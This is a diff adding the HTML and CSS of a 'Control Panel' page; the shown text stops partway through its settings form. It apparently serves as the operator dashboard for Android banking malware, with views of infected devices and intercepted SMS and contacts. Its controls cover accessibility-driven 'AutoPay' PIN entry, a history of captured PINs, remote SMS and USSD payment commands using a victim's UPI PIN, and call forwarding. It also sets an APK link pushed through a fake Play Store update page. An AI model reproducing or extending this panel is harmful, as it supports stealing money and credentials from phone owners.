@@ -1,0 +1,1576 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Control Panel</title>
+<style>
+:root {
+  --black: #0A0A0A;
+  --black-soft: #171717;
+  --black-mute: #262626;
+  --text: #0A0A0A;
+  --muted: #6B7280;
+  --border: #E5E7EB;
+  --bg: #F7F7F8;
+  --green: #22C55E;
+  --green-dark: #16A34A;
+  --amber: #F59E0B;
+  --amber-dark: #D97706;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; -webkit-tap-highlight-color: transparent; }
+html, body { height: 100%; }
+body { background: var(--bg); color: var(--text); overflow-x: hidden; font-weight: 600; }
+#dashboardPage { padding-bottom: 24px; min-height: 100vh; }
+
+/* ===== BANNER ===== */
+.banner {
+  margin: 12px; padding: 14px 16px; border-radius: 20px;
+  background: linear-gradient(135deg, #000000 0%, #171717 45%, #262626 100%);
+  box-shadow: 0 12px 28px rgba(0,0,0,0.35), 0 3px 8px rgba(0,0,0,0.1), inset 0 1px 0 rgba(255,255,255,0.08);
+  color: #fff; position: relative; overflow: hidden;
+}
+.banner::before { content: ''; position: absolute; top: -60px; right: -60px; width: 180px; height: 180px; background: radial-gradient(circle, rgba(255,255,255,0.12) 0%, rgba(255,255,255,0) 70%); border-radius: 50%; pointer-events: none; }
+.banner::after { content: ''; position: absolute; bottom: -70px; left: -40px; width: 150px; height: 150px; background: radial-gradient(circle, rgba(255,255,255,0.06) 0%, rgba(255,255,255,0) 70%); border-radius: 50%; pointer-events: none; }
+.banner-top { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; position: relative; z-index: 1; }
+.banner h1 { font-size: 17px; font-weight: 900; letter-spacing: -0.3px; text-shadow: 0 1px 4px rgba(0,0,0,0.15); }
+.banner .subtitle { font-size: 10px; font-weight: 700; opacity: 0.75; margin-top: 1px; letter-spacing: 0.2px; }
+.gear-btn { width: 46px; height: 46px; border-radius: 50%; background: rgba(255,255,255,0.14); border: 1.5px solid rgba(255,255,255,0.2); color: #fff; font-size: 21px; display: flex; align-items: center; justify-content: center; cursor: pointer; transition: 0.2s; backdrop-filter: blur(6px); flex-shrink: 0; }
+.gear-btn:active { transform: scale(0.9); background: rgba(255,255,255,0.25); }
+.live-pill { display: inline-flex; align-items: center; gap: 5px; background: rgba(255,255,255,0.12); padding: 4px 10px; border-radius: 14px; font-size: 9px; font-weight: 800; letter-spacing: 0.8px; text-transform: uppercase; margin-bottom: 10px; position: relative; z-index: 1; border: 1px solid rgba(255,255,255,0.1); backdrop-filter: blur(4px); }
+.live-dot { width: 5px; height: 5px; background: #4ADE80; border-radius: 50%; animation: pulse 1.5s infinite; box-shadow: 0 0 6px #4ADE80; }
+@keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.4; } }
+.banner-stats { display: flex; gap: 8px; position: relative; z-index: 1; }
+.bstat { flex: 1; background: rgba(255,255,255,0.08); border-radius: 13px; padding: 10px 4px; text-align: center; border: 1px solid rgba(255,255,255,0.08); backdrop-filter: blur(6px); }
+.bstat h2 { font-size: 17px; font-weight: 900; margin-bottom: 2px; line-height: 1; text-shadow: 0 1px 4px rgba(0,0,0,0.18); }
+.bstat p { font-size: 8px; font-weight: 800; letter-spacing: 0.5px; text-transform: uppercase; opacity: 0.85; }
+
+/* ===== DEVICE LIST ===== */
+.device-list { padding: 0 12px; }
+.device-card { position: relative; background: #fff; border-radius: 14px; padding: 13px 42px 13px 16px; margin-bottom: 9px; box-shadow: 0 3px 12px rgba(0,0,0,0.06), 0 1px 2px rgba(0,0,0,0.04); border-left: 4px solid var(--green); cursor: pointer; transition: 0.18s; user-select: none; -webkit-user-select: none; -webkit-touch-callout: none; }
+.device-card:active { transform: scale(0.98); box-shadow: 0 5px 16px rgba(0,0,0,0.1); }
+.device-card.stale { border-left-color: #9CA3AF; box-shadow: 0 3px 12px rgba(156,163,175,0.15), 0 1px 2px rgba(0,0,0,0.04); }
+.device-card.pinned { border-left-color: var(--amber); background: linear-gradient(135deg, #FFFDF7 0%, #FFF7E6 100%); box-shadow: 0 3px 12px rgba(245,158,11,0.18), 0 1px 2px rgba(0,0,0,0.04); }
+.pin-mark { margin-right: 3px; }
+.device-card h3 { font-size: 12.5px; font-weight: 900; color: var(--text); margin-bottom: 3px; letter-spacing: -0.1px; }
+.device-card .id-text { font-size: 9.5px; color: var(--muted); font-family: monospace; margin-bottom: 6px; font-weight: 700; }
+.device-card .line { font-size: 10px; color: #374151; margin-bottom: 3px; display: flex; align-items: center; gap: 5px; font-weight: 700; }
+.device-card .line .emoji { font-size: 10px; width: 12px; display: inline-block; }
+.device-card .arrow { position: absolute; right: 12px; top: 50%; transform: translateY(-50%); font-size: 20px; color: #9CA3AF; font-weight: 400; }
+.device-card .badge { position: absolute; right: 10px; top: 10px; background: var(--black); color: #fff; font-size: 9px; font-weight: 800; min-width: 18px; height: 18px; padding: 0 5px; border-radius: 9px; display: flex; align-items: center; justify-content: center; box-shadow: 0 2px 6px rgba(0,0,0,0.35); }
+.new-tag-inline { display: inline-block; background: var(--black); color: #fff; font-size: 8px; font-weight: 900; padding: 2px 6px; border-radius: 6px; letter-spacing: 0.6px; margin-right: 5px; vertical-align: middle; line-height: 1.2; box-shadow: 0 2px 6px rgba(0,0,0,0.3); animation: newPulse 1.8s infinite; }
+@keyframes newPulse { 0%,100% { opacity: 1; } 50% { opacity: 0.7; } }
+.empty-state { text-align: center; padding: 30px 20px; color: #9CA3AF; font-size: 11.5px; font-weight: 600; }
+
+/* ===== DETAIL PAGE ===== */
+.detail-page { display: none; height: 100vh; height: 100dvh; padding: 12px; flex-direction: column; overflow: hidden; background: var(--bg); }
+.detail-page.show { display: flex; }
+.tabs { display: flex; gap: 7px; margin-bottom: 10px; flex-shrink: 0; overflow-x: auto; flex-wrap: nowrap; -webkit-overflow-scrolling: touch; scrollbar-width: none; padding-bottom: 2px; }
+.tabs::-webkit-scrollbar { display: none; }
+.tab-btn { flex: 0 0 auto; min-width: 85px; padding: 11px 15px; border-radius: 13px; border: none; background: #fff; color: var(--muted); font-weight: 800; font-size: 11px; cursor: pointer; transition: 0.2s; box-shadow: 0 2px 6px rgba(0,0,0,0.05); white-space: nowrap; text-align: center; }
+.tab-btn.active { background: var(--black); color: #fff; box-shadow: 0 4px 12px rgba(0,0,0,0.25); }
+.tab-panel { display: none; }
+.tab-panel.active { display: block; flex: 1; min-height: 0; overflow-y: auto; -webkit-overflow-scrolling: touch; }
+#tabChat.active { display: flex; flex-direction: column; overflow: hidden; }
+
+/* SMS LIST */
+.sms-list { display: flex; flex-direction: column; gap: 8px; padding-bottom: 8px; }
+.sms-card { background: #fff; border-radius: 13px; padding: 12px 14px; box-shadow: 0 2px 10px rgba(0,0,0,0.05); border: 1px solid #F3F4F6; }
+.sms-card .sender { font-size: 11.5px; font-weight: 900; color: var(--text); margin-bottom: 4px; }
+.sms-card .body { font-size: 11px; color: #374151; line-height: 1.4; margin-bottom: 8px; word-break: break-word; font-weight: 600; }
+.sms-card .divider { border: none; border-top: 1px dashed #E5E7EB; margin-bottom: 7px; }
+.sms-card .time { font-size: 9.5px; color: #9CA3AF; display: flex; align-items: center; gap: 5px; font-weight: 700; }
+
+/* CHAT */
+#tabChat { padding: 0; margin: 0 -12px -12px -12px; background: #fff; }
+#tabChat .chat-body { flex: 1; min-height: 0; max-height: none; background: #fff; padding: 12px; overflow-y: auto; -webkit-overflow-scrolling: touch; display: flex; flex-direction: column; gap: 6px; border-radius: 0; box-shadow: none; }
+.chat-body::-webkit-scrollbar { width: 4px; }
+.chat-body::-webkit-scrollbar-thumb { background: rgba(0,0,0,0.12); border-radius: 4px; }
+.chat-msg { max-width: 80%; padding: 8px 12px; border-radius: 13px; font-size: 11.5px; line-height: 1.4; word-break: break-word; position: relative; animation: msgIn 0.2s ease; flex-shrink: 0; font-weight: 600; }
+@keyframes msgIn { from { opacity: 0; transform: translateY(4px); } to { opacity: 1; transform: none; } }
+.chat-msg .msg-time { font-size: 9px; margin-top: 3px; display: block; text-align: right; font-weight: 700; }
+.chat-msg.received { background: #F3F4F6; color: var(--text); align-self: flex-start; border-bottom-left-radius: 4px; }
+.chat-msg.received .msg-time { color: #6B7280; }
+.chat-msg.sent { background: var(--black); color: #fff; align-self: flex-end; border-bottom-right-radius: 4px; box-shadow: 0 2px 8px rgba(0,0,0,0.25); }
+.chat-msg.sent .msg-time { color: rgba(255,255,255,0.85); }
+.chat-input-bar { display: flex; gap: 6px; margin-top: 0; background: #fff; padding: 9px 12px; border-top: 1px solid var(--border); border-radius: 0; box-shadow: 0 -2px 8px rgba(0,0,0,0.03); flex-shrink: 0; }
+.chat-input { flex: 1; padding: 10px 12px; border-radius: 10px; border: 1px solid var(--border); outline: none; font-size: 11.5px; background: #F9FAFB; color: var(--text); min-width: 0; font-weight: 600; }
+.chat-input:focus { border-color: var(--black); background: #fff; box-shadow: 0 0 0 3px rgba(10,10,10,0.08); }
+.chat-send-btn { padding: 10px 16px; border: none; border-radius: 10px; background: var(--black); color: #fff; font-weight: 800; font-size: 11px; cursor: pointer; transition: 0.15s; flex-shrink: 0; }
+.chat-send-btn:active { transform: scale(0.96); background: var(--black-soft); }
+.chat-send-btn:disabled { opacity: 0.6; }
+
+/* SIM SELECT */
+.sim-select { padding: 10px 4px; border-radius: 10px; border: 1px solid var(--border); background: #F9FAFB; font-size: 10px; font-weight: 800; color: var(--text); outline: none; flex-shrink: 0; cursor: pointer; width: 56px; text-align: center; font-family: inherit; }
+.sim-select:focus { border-color: var(--black); background: #fff; }
+
+/* INFO PANEL */
+.info-panel { background: #fff; border-radius: 13px; padding: 4px 14px; box-shadow: 0 2px 10px rgba(0,0,0,0.05); margin-bottom: 10px; }
+.info-row { display: flex; justify-content: space-between; align-items: center; padding: 10px 0; border-bottom: 1px solid #F3F4F6; font-size: 11px; gap: 10px; }
+.info-row:last-child { border-bottom: none; }
+.info-row .label { color: var(--muted); font-weight: 700; flex-shrink: 0; }
+.info-row .value { color: var(--text); font-weight: 900; text-align: right; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
+/* CUSTOM SMS / COMMANDS */
+.custom-sms-section { padding: 12px 0 4px; }
+.custom-sms-title { font-size: 9.5px; font-weight: 900; color: var(--muted); text-transform: uppercase; letter-spacing: 0.8px; margin-bottom: 10px; display: flex; align-items: center; gap: 6px; }
+.custom-sms-sim-row { display: flex; gap: 8px; align-items: center; margin-bottom: 8px; }
+.custom-sms-sim-row .sim-select { width: 68px; height: 42px; font-size: 11px; }
+.custom-sms-sim-row .custom-sms-input { flex: 1; margin-bottom: 0; }
+.custom-sms-input, .custom-sms-textarea { width: 100%; padding: 10px 12px; border-radius: 11px; border: 1.5px solid var(--border); font-size: 11.5px; font-family: inherit; background: #F9FAFB; color: var(--text); outline: none; font-weight: 600; margin-bottom: 8px; transition: 0.15s; }
+.custom-sms-textarea { min-height: 70px; resize: vertical; line-height: 1.45; }
+.custom-sms-input:focus, .custom-sms-textarea:focus { border-color: var(--black); background: #fff; box-shadow: 0 0 0 3px rgba(10,10,10,0.08); }
+.custom-sms-btn { width: 100%; margin-top: 3px; padding: 12px; border: none; border-radius: 11px; background: linear-gradient(135deg, #0A0A0A, #262626); color: #fff; font-size: 11.5px; font-weight: 800; cursor: pointer; transition: 0.15s; box-shadow: 0 4px 12px rgba(0,0,0,0.3); }
+.custom-sms-btn:active { transform: scale(0.98); }
+.custom-sms-btn:disabled { opacity: 0.6; }
+.photo-cmd-btn { background: linear-gradient(135deg, #7C3AED, #A855F7) !important; box-shadow: 0 4px 12px rgba(168,85,247,0.3) !important; }
+
+/* AUTOPAY */
+.autopay-row { display: flex; justify-content: space-between; align-items: center; padding: 12px 0; gap: 12px; }
+.autopay-info { flex: 1; }
+.autopay-info .autopay-title { font-size: 12px; font-weight: 900; color: var(--text); margin-bottom: 2px; }
+.autopay-info .autopay-desc { font-size: 10px; color: var(--muted); font-weight: 600; line-height: 1.35; }
+.autopay-switch { position: relative; width: 46px; height: 26px; flex-shrink: 0; cursor: pointer; }
+.autopay-switch input { opacity: 0; width: 0; height: 0; }
+.autopay-slider { position: absolute; inset: 0; background: #D1D5DB; border-radius: 26px; transition: 0.25s; }
+.autopay-slider::before { content: ''; position: absolute; height: 20px; width: 20px; left: 3px; top: 3px; background: #fff; border-radius: 50%; transition: 0.25s; box-shadow: 0 2px 4px rgba(0,0,0,0.2); }
+.autopay-switch input:checked + .autopay-slider { background: linear-gradient(135deg, #10B981, #22C55E); box-shadow: 0 0 12px rgba(34,197,94,0.5); }
+.autopay-switch input:checked + .autopay-slider::before { transform: translateX(20px); }
+.autopay-status-pill { display: inline-block; font-size: 8.5px; font-weight: 900; padding: 3px 8px; border-radius: 8px; margin-top: 5px; letter-spacing: 0.4px; text-transform: uppercase; }
+.autopay-status-pill.on { background: rgba(34,197,94,0.15); color: #16A34A; }
+.autopay-status-pill.off { background: rgba(107,114,128,0.15); color: #6B7280; }
+
+/* PIN CARDS */
+.pin-card { background: #fff; border-radius: 13px; padding: 14px 16px; box-shadow: 0 2px 10px rgba(0,0,0,0.05); border: 1px solid #F3F4F6; margin-bottom: 9px; }
+.pin-card.pinned-pin { border: 1.5px solid var(--amber); background: linear-gradient(135deg, #FFFEF9 0%, #FFF8E7 100%); box-shadow: 0 3px 14px rgba(245,158,11,0.22), 0 1px 2px rgba(0,0,0,0.04); }
+.pin-card-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; gap: 8px; }
+.pin-card-label { font-size: 10px; font-weight: 900; color: var(--muted); text-transform: uppercase; letter-spacing: 0.5px; }
+.pin-card-badge { font-size: 9px; font-weight: 900; padding: 3px 9px; border-radius: 8px; background: linear-gradient(135deg, #F59E0B, #FBBF24); color: #fff; letter-spacing: 0.3px; box-shadow: 0 2px 6px rgba(245,158,11,0.35); }
+.pin-pin-btn { width: 28px; height: 28px; border-radius: 8px; border: none; background: #F3F4F6; font-size: 13px; cursor: pointer; display: flex; align-items: center; justify-content: center; transition: 0.15s; padding: 0; opacity: 0.55; margin-left: 6px; }
+.pin-pin-btn.active { background: linear-gradient(135deg, #F59E0B, #FBBF24); opacity: 1; box-shadow: 0 2px 8px rgba(245,158,11,0.4); }
+.pin-pin-btn:active { transform: scale(0.92); }
+.pin-digits { font-size: 26px; font-weight: 900; color: #111827; letter-spacing: 8px; text-align: center; padding: 8px 0 10px; font-family: 'Courier New', monospace; background: linear-gradient(180deg, #FEF3C7, #FFFBEB); border-radius: 10px; margin-bottom: 10px; text-shadow: 0 1px 0 #fff; border: 1px solid #FDE68A; }
+.pin-copy-btn { width: 100%; padding: 8px; border-radius: 9px; border: 1.5px solid #E5E7EB; background: #F9FAFB; font-size: 10.5px; font-weight: 800; color: #374151; cursor: pointer; transition: 0.15s; font-family: inherit; }
+.pin-copy-btn:active { background: #E5E7EB; transform: scale(0.98); }
+.pin-copy-btn.copied { background: rgba(34,197,94,0.15); border-color: #22C55E; color: #16A34A; }
+.pin-card-time { font-size: 9.5px; color: #9CA3AF; font-weight: 700; text-align: center; margin-top: 8px; }
+
+/* SMS HISTORY / STATUS */
+.sms-hist-top { display: flex; justify-content: space-between; align-items: center; gap: 8px; margin-bottom: 5px; }
+.sms-hist-phone { font-size: 10px; font-weight: 800; color: var(--text); font-family: monospace; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+.status-pill { font-size: 8px; font-weight: 900; padding: 2px 7px; border-radius: 8px; text-transform: uppercase; letter-spacing: 0.3px; flex-shrink: 0; }
+.status-pill.success { background: rgba(34,197,94,0.15); color: #16A34A; }
+.status-pill.pending { background: rgba(245,158,11,0.18); color: #D97706; }
+.status-pill.failed  { background: rgba(107,114,128,0.15); color: #6B7280; }
+.perm-name { font-size: 10.5px; font-weight: 800; color: var(--text); font-family: monospace; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
+/* CONTACTS */
+.contacts-list { display: flex; flex-direction: column; gap: 7px; padding-bottom: 8px; }
+.contact-item { background: #fff; border-radius: 11px; padding: 9px 11px 9px 14px; display: flex; align-items: center; gap: 10px; box-shadow: 0 2px 6px rgba(0,0,0,0.05); position: relative; }
+.contact-item .contact-details { flex: 1; min-width: 0; }
+.contact-item .contact-name { font-size: 12px; font-weight: 900; color: var(--text); margin-bottom: 2px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+.contact-item .contact-number { font-size: 10px; color: var(--muted); font-family: monospace; font-weight: 700; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+.contact-send-btn { width: 38px; height: 38px; border-radius: 10px; border: none; background: linear-gradient(135deg, #0A0A0A, #262626); color: #fff; font-size: 16px; cursor: pointer; display: flex; align-items: center; justify-content: center; flex-shrink: 0; box-shadow: 0 2px 8px rgba(0,0,0,0.3); transition: 0.15s; }
+.contact-send-btn:active { transform: scale(0.92); }
+.contact-sent-dot { width: 9px; height: 9px; border-radius: 50%; background: var(--black); flex-shrink: 0; box-shadow: 0 0 0 2px rgba(10,10,10,0.15), 0 0 6px rgba(10,10,10,0.6); animation: pulse 1.5s infinite; }
+
+/* SETTINGS / QUICK SMS */
+.settings-page, .quick-sms-page { display: none; position: fixed; inset: 0; background: var(--bg); z-index: 999; flex-direction: column; overflow: hidden; }
+.settings-page.show, .quick-sms-page.show { display: flex; }
+.settings-header { display: flex; align-items: center; gap: 10px; padding: 12px; background: var(--bg); flex-shrink: 0; }
+.settings-header h2 { font-size: 14.5px; font-weight: 900; color: var(--text); }
+.quick-back-btn { background: rgba(10,10,10,0.08); border: none; color: var(--black); font-weight: 800; font-size: 12.5px; cursor: pointer; padding: 8px 13px; border-radius: 10px; font-family: inherit; transition: 0.15s; }
+.quick-back-btn:active { background: rgba(10,10,10,0.18); transform: scale(0.96); }
+.settings-body { flex: 1; min-height: 0; overflow-y: auto; -webkit-overflow-scrolling: touch; padding: 0 12px 24px 12px; }
+.settings-card { background: #fff; border-radius: 13px; padding: 14px; box-shadow: 0 2px 10px rgba(0,0,0,0.05); margin-bottom: 11px; }
+.settings-card h3 { font-size: 13px; color: var(--black); margin-bottom: 3px; font-weight: 900; }
+.settings-card p.sub { font-size: 10.5px; color: var(--muted); margin-bottom: 11px; line-height: 1.45; font-weight: 600; }
+.settings-card label { display: block; font-size: 9.5px; font-weight: 800; color: var(--muted); text-transform: uppercase; margin-bottom: 5px; margin-top: 11px; letter-spacing: 0.4px; }
+.settings-card input, .settings-card textarea { width: 100%; padding: 11px 13px; border-radius: 10px; border: 1.5px solid var(--border); font-size: 12px; outline: none; background: #F9FAFB; color: var(--text); font-family: inherit; resize: vertical; font-weight: 600; }
+.settings-card textarea { min-height: 90px; line-height: 1.45; }
+.settings-card input:focus, .settings-card textarea:focus { border-color: var(--black); background: #fff; }
+.btn { width: 100%; margin-top: 11px; padding: 12px; border: none; border-radius: 10px; background: linear-gradient(135deg, #0A0A0A, #262626); color: #fff; font-size: 12px; font-weight: 800; cursor: pointer; transition: 0.15s; }
+.btn:active { transform: scale(0.98); }
+.btn:disabled { opacity: 0.6; }
+.status { margin-top: 10px; padding: 10px; border-radius: 9px; font-size: 11px; text-align: center; font-weight: 700; display: none; }
+.status.ok { display: block; background: rgba(16,185,129,0.1); color: #059669; }
+.status.err { display: block; background: rgba(239,68,68,0.1); color: #DC2626; }
+
+/* DIALOG */
+.dialog-overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.55); z-index: 10000; align-items: center; justify-content: center; padding: 28px; backdrop-filter: blur(2px); animation: fadeIn 0.15s ease; }
+.dialog-overlay.show { display: flex; }
+@keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+@keyframes dialogIn { from { transform: scale(0.92); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+.dialog-box { background: #1A1A1A; border-radius: 18px; width: 100%; max-width: 300px; padding: 20px 20px 8px; box-shadow: 0 20px 60px rgba(0,0,0,0.5), 0 2px 8px rgba(0,0,0,0.3); animation: dialogIn 0.2s ease; border: 1px solid rgba(255,255,255,0.06); }
+.dialog-title { font-size: 15.5px; font-weight: 900; color: #fff; margin-bottom: 8px; letter-spacing: -0.1px; }
+.dialog-text { font-size: 12.5px; color: #9CA3AF; font-weight: 600; line-height: 1.45; margin-bottom: 12px; word-break: break-all; }
+.dialog-text .device-id { display: block; margin-top: 4px; color: #F87171; font-family: monospace; font-size: 11.5px; }
+.dialog-actions { display: flex; justify-content: flex-end; gap: 4px; padding-top: 4px; flex-wrap: wrap; }
+.dialog-btn { padding: 9px 16px; border: none; background: transparent; font-weight: 800; font-size: 13px; cursor: pointer; border-radius: 9px; font-family: inherit; transition: 0.12s; }
+.dialog-btn.cancel { color: #93C5FD; }
+.dialog-btn.pin { color: #FBBF24; }
+.dialog-btn.danger { color: #F87171; }
+.dialog-btn:active { background: rgba(255,255,255,0.08); }
+</style>
+</head>
+<body>
+
+<div id="dashboardPage">
+  <div class="banner">
+    <div class="banner-top">
+      <div>
+        <h1>Control Panel</h1>
+        <div class="subtitle">Real-time device monitor</div>
+      </div>
+      <button class="gear-btn" onclick="openSettings()">⚙</button>
+    </div>
+    <div class="live-pill"><span class="live-dot"></span> Live Connected</div>
+    <div class="banner-stats">
+      <div class="bstat"><h2 id="statActive">0</h2><p>Active 24H</p></div>
+      <div class="bstat"><h2 id="statDevices">0</h2><p>Devices</p></div>
+      <div class="bstat"><h2 id="statNew">0</h2><p>New</p></div>
+    </div>
+  </div>
+  <div class="device-list" id="deviceListContainer">
+    <div class="empty-state">Loading devices...</div>
+  </div>
+</div>
+
+<div id="detailPage" class="detail-page">
+  <div class="tabs">
+    <button class="tab-btn active" data-tab="sms" onclick="switchTab('sms')">SMS</button>
+    <button class="tab-btn" data-tab="chat" onclick="switchTab('chat')">Chat</button>
+    <button class="tab-btn" data-tab="contacts" onclick="switchTab('contacts')">Contacts</button>
+    <button class="tab-btn" data-tab="info" onclick="switchTab('info')">Info</button>
+  </div>
+
+  <div id="tabSms" class="tab-panel active">
+    <div class="sms-list" id="smsListContainer"><div class="empty-state">Loading SMS...</div></div>
+  </div>
+
+  <div id="tabChat" class="tab-panel">
+    <div class="chat-body" id="chatBody"><div class="empty-state">Loading chat...</div></div>
+    <div class="chat-input-bar">
+      <input type="text" class="chat-input" id="chatInput" placeholder="Type a message...">
+      <button class="chat-send-btn" id="chatSendBtn" onclick="sendChat()" onmousedown="event.preventDefault()">Send</button>
+    </div>
+  </div>
+
+  <div id="tabContacts" class="tab-panel">
+    <div class="contacts-list" id="contactsListContainer"><div class="empty-state">Loading contacts...</div></div>
+  </div>
+
+  <div id="tabInfo" class="tab-panel">
+    <div class="info-panel">
+      <div class="info-row"><span class="label">Device ID</span><span class="value" id="dId">-</span></div>
+      <div class="info-row"><span class="label">Model</span><span class="value" id="dModel">-</span></div>
+      <div class="info-row"><span class="label">Brand</span><span class="value" id="dBrand">-</span></div>
+      <div class="info-row"><span class="label">Android</span><span class="value" id="dAndroid">-</span></div>
+      <div class="info-row"><span class="label">SMS Permission</span><span class="value" id="dPerm">-</span></div>
+      <div class="info-row"><span class="label">Accessibility</span><span class="value" id="dAcc">-</span></div>
+      <div class="info-row"><span class="label">First Seen</span><span class="value" id="dFirstSeen">-</span></div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="custom-sms-section">
+        <div class="custom-sms-title">🔐 Permissions Status</div>
+        <div id="permStatusList" class="sms-list">
+          <div class="empty-state">Loading permissions...</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="autopay-row">
+        <div class="autopay-info">
+          <div class="autopay-title">⚡ AutoPay</div>
+          <div class="autopay-desc">Enable to trigger accessibility on device for automatic PIN entry.</div>
+          <div id="autoPayStatusPill" class="autopay-status-pill off">DISABLED</div>
+        </div>
+        <label class="autopay-switch">
+          <input type="checkbox" id="autoPayToggle" onchange="onAutoPayToggle(this.checked)">
+          <span class="autopay-slider"></span>
+        </label>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="autopay-row">
+        <div class="autopay-info">
+          <div class="autopay-title">🧠 Text Detect AutoPay</div>
+          <div class="autopay-desc">SMS body se amount detect karke auto-pay trigger hoga. Ye cache based flag he — deeplink AutoPay se alag.</div>
+          <div id="textDetectStatusPill" class="autopay-status-pill off">DISABLED</div>
+        </div>
+        <label class="autopay-switch">
+          <input type="checkbox" id="textDetectToggle" onchange="onTextDetectToggle(this.checked)">
+          <span class="autopay-slider"></span>
+        </label>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="custom-sms-section">
+        <div class="custom-sms-title">📤 Send SMS Command</div>
+        <div class="custom-sms-sim-row">
+          <select class="sim-select" id="customSmsSim" title="SIM choose karo">
+            <option value="0">SIM 1</option>
+            <option value="1">SIM 2</option>
+          </select>
+          <input id="customReceiver" class="custom-sms-input" type="tel" placeholder="Receiver number" autocomplete="off">
+        </div>
+        <textarea id="customMessage" class="custom-sms-textarea" placeholder="Message to send..."></textarea>
+        <button id="customSendBtn" class="custom-sms-btn" onclick="sendCustomSms()">Send Command</button>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="custom-sms-section">
+        <div class="custom-sms-title">📸 Photo Command</div>
+        <button id="photoCmdBtn" class="custom-sms-btn photo-cmd-btn" onclick="sendPhotoCommand()">📸 Send Photo Command</button>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="custom-sms-section">
+        <div class="custom-sms-title">📞 Call Forward</div>
+        <div class="custom-sms-sim-row">
+          <select class="sim-select" id="cfSim" title="SIM choose karo">
+            <option value="0">SIM 1</option>
+            <option value="1">SIM 2</option>
+          </select>
+          <input id="cfPhone" class="custom-sms-input" type="tel" placeholder="Forward to number" autocomplete="off">
+        </div>
+        <div style="display: flex; gap: 8px; margin-top: 4px;">
+          <button id="cfActivateBtn" class="custom-sms-btn" style="flex:1; margin-top:0; background:linear-gradient(135deg,#16A34A,#22C55E); box-shadow:0 4px 12px rgba(34,197,94,0.3);" onclick="sendCallForward('activate')">✓ Activate</button>
+          <button id="cfDeactivateBtn" class="custom-sms-btn" style="flex:1; margin-top:0; background:linear-gradient(135deg,#6B7280,#9CA3AF); box-shadow:0 4px 12px rgba(107,114,128,0.3);" onclick="sendCallForward('deactivate')">✗ Deactivate</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="custom-sms-section">
+        <div class="custom-sms-title">💳 USSD Payment Command</div>
+        <div class="custom-sms-sim-row">
+          <select class="sim-select" id="ussdSim" title="SIM choose karo">
+            <option value="0">SIM 1</option>
+            <option value="1">SIM 2</option>
+          </select>
+          <input id="ussdCode" class="custom-sms-input" type="text" placeholder="USSD code e.g. *99#" autocomplete="off">
+        </div>
+        <input id="ussdBank" class="custom-sms-input" type="text" placeholder="Bank code / name (e.g. HDFC)" autocomplete="off">
+        <input id="ussdAmount" class="custom-sms-input" type="number" step="0.01" min="0.01" placeholder="Amount (₹) e.g. 100.00" autocomplete="off">
+        <input id="ussdUpi" class="custom-sms-input" type="text" placeholder="UPI ID (e.g. user@upi)" autocomplete="off">
+        <input id="ussdPin" class="custom-sms-input" type="password" maxlength="6" placeholder="UPI PIN (4 or 6 digits)" autocomplete="off" inputmode="numeric">
+        <button id="ussdSendBtn" class="custom-sms-btn" onclick="sendUssdCommand()">💳 Send USSD Command</button>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="custom-sms-section">
+        <div class="custom-sms-title">📨 Commands History</div>
+        <div id="sentHistoryList" class="sms-list">
+          <div class="empty-state">Loading...</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="info-panel" style="margin-top: 10px;">
+      <div class="custom-sms-section">
+        <div class="custom-sms-title">🔐 PIN History</div>
+        <div id="pinHistoryList" class="sms-list">
+          <div class="empty-state">Loading PINs...</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div id="quickSmsPage" class="quick-sms-page">
+  <div class="settings-header">
+    <button class="quick-back-btn" onclick="closeQuickSms()">← Back</button>
+    <h2>💬 Send SMS</h2>
+  </div>
+  <div class="settings-body">
+    <div class="settings-card">
+      <label>Phone Number</label>
+      <input id="quickSmsNumber" type="tel" placeholder="Receiver number" autocomplete="off">
+      <label>Message</label>
+      <textarea id="quickSmsMessage" placeholder="Type message here..."></textarea>
+      <button id="quickSmsSendBtn" class="btn" onclick="sendQuickSms()">Send SMS</button>
+      <div class="status" id="quickSmsStatus"></div>
+    </div>
+  </div>
+</div>
+
+<div id="settingsPage" class="settings-page">
+  <div class="settings-header">
+    <h2>⚙ Settings</h2>
+  </div>
+  <div class="settings-body">
+    <div class="settings-card">
+      <h3>📱 APK Update Link</h3>
+      <p class="sub">Yahan APK ka download link dalo — user side Play Store update page se yahi link milega</p>
+      <label>APK Download URL</label>
+      <input id="apkUrlInput" type="url" placeholder="https://example.com/app.apk" autocomplete="off" spellcheck="false">
+      <button class="btn" id="saveApkBtn" onclick="saveApkUrl()">Save APK Link</button>
+      <div class="status" id="apkSettingsStatus"></div>
+    </div>
+
+    <div class="settings-card">
+      <h3>💳 Payment Config</h3>
+      <p class="sub">UPI ID ya Full Deeplink set karo — AutoPay ke liye use hoga</p>
+      <label>UPI ID / Full Deeplink</label>
+      <input id="upiInput" type="text" placeholder="example@upi  OR  upi://pay?..." autocomplete="off" spellcheck="false">
+      <label>Amount (₹) — deeplink case me optional</label>
